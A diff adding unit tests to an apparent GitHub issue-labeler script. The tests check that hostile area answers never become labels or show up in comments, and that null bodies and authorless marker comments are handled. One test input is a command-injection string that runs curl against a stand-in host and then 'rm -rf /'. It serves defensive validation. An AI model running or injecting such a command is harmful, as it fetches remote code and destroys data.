@@ -228,6 +228,52 @@ describe('main', () => {
     ]);
   });
 
+  it('never adds a label from a hostile area answer and never repeats it in the comment', () => {
+    for (const area of [
+      '$(curl evil); rm -rf /',
+      'mobile,admin',
+      'area:db',
+      '__proto__',
+    ]) {
+      const result = run(['9'], { body: formBody(HIGH, area) });
+      expect(result.exitCode).toBe(0);
+      expect(result.writes[0]?.args).toEqual([
+        'issue',
+        'edit',
+        '9',
+        '--add-label',
+        'priority:high',
+      ]);
+      expect(result.writes[1]?.args).toEqual([
+        'issue',
+        'comment',
+        '9',
+        '--body-file',
+        '-',
+      ]);
+      expect(result.writes[1]?.stdin).not.toContain(area);
+    }
+  });
+
+  it('fails without editing when gh returns a null body', () => {
+    const result = run(['9'], {
+      body: '',
+      viewStdout: '{"body":null,"labels":[],"comments":[]}',
+    });
+    expect(result.exitCode).toBe(1);
+    expect(result.writes).toEqual([]);
+  });
+
+  it('counts a marker comment with no author as not posted by the labeler', () => {
+    const viewStdout = JSON.stringify({
+      body: formBody(null, 'db'),
+      labels: [{ name: 'area:db' }],
+      comments: [{ author: null, body: MARKER }],
+    });
+    const result = run(['9'], { body: '', viewStdout });
+    expect(result.writes.map((call) => call.args[1])).toEqual(['comment']);
+  });
+
   it('leaves a group unchanged and comments once when its heading is missing', () => {
     const result = run(['9'], {
       body: formBody(null, 'docs'),
